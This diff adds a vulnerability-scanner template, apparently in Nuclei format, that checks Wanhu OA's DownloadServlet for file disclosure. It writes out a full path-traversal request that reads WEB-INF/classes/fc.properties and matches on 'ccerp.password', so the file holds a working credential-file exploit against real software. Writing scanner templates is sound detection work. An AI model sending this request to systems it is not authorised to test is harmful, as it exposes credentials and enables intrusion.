@@ -1,0 +1,21 @@
+id: wanhuoa-downloadservlet-lfi
+info:
+  name: Wanhu OA DownloadServlet - Remote File Disclosure
+  severity: high
+  tags:
+  - oa
+  - wanhu
+  - lfi
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/defaultroot/DownloadServlet?modeType=0&key=x&path=..&FileName=WEB-INF/classes/fc.properties&name=x&encrypt=x&cd=&downloadAll=2'
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - status_code == 200
+    - contains(body,'ccerp.password')
+    - contains(header,'application/x-msdownload')
+    condition: and
